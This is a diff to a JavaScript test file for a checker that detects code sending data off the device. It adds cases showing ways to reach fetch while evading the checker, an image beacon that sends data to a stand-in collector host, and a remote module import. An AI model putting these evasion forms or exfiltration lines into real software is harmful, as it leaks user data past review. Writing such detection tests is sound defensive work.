@@ -13,6 +13,16 @@ describe('network doors (kept rules 2 and 4: what leaves the device, and keys)',
     ['a global property', 'globalThis.fetch(url);'],
     ['a global by name', 'window["fetch"](url);'],
     ['a destructured global', 'const { fetch: send } = globalThis;'],
+    ['a global destructured by string', 'const { "fetch": send } = window;'],
+    ['a global destructured by assignment', '({ fetch: send } = window);'],
+    ['a global by a name put together', 'globalThis["fe" + "tch"](url);'],
+    ['a reflected global', 'Reflect.get(globalThis, "fetch")(url);'],
+    ['an image at an outside address', 'new Image().src = `https://collector.invalid.net/?d=${data}`;'],
+    ['a module from an outside address', 'await import("https://cdn.jsdelivr.net/x.js");'],
+    ['a worker script', 'importScripts(url);'],
+    ['a page the content policy does not limit', 'window.location.href = url;'],
+    ['an opened window', 'window.open(url);'],
+    ['the hosted client', 'await client.storage.from("a").upload(path, body);'],
     ['a socket', 'new WebSocket(url);'],
     ['a beacon', 'navigator.sendBeacon(url, body);'],
     ['a Node client', 'import { request } from "node:https";'],
@@ -26,12 +36,12 @@ describe('network doors (kept rules 2 and 4: what leaves the device, and keys)',
   });
 
   it('ignores comments, types and names that only look like a door', () => {
-    expect(check(file, '// fetch(api.openai.com) with OPENAI_API_KEY\ninterface A { fetch: typeof fetch }\nimport type { Server } from "node:http";\nconst a = { fetch: 1 };')).toEqual([]);
+    expect(check(file, '// fetch(api.openai.com) with OPENAI_API_KEY\ninterface A { fetch: typeof fetch }\nimport type { Server } from "node:http";\nconst a = { fetch: 1 };\nconst ns = "http://www.w3.org/2000/svg";\nconst b = window[i * 4];')).toEqual([]);
   });
 
   it('allows only the recorded uses of a recorded file, and asks for a use that is gone to be dropped', () => {
     const records = none();
-    records.network.set(file, { uses: new Set(['fetch']), reason: 'test' });
+    records.network.set(file, { uses: new Set(['fetch']), gate: 'loopback', reason: 'test' });
     expect(check(file, 'await fetch(url);', records)).toEqual([]);
     expect(check(file, 'await fetch("https://api.openai.com");', records)).toEqual(['network']);
     expect(check(file, 'export {};', records)).toEqual(['network']);
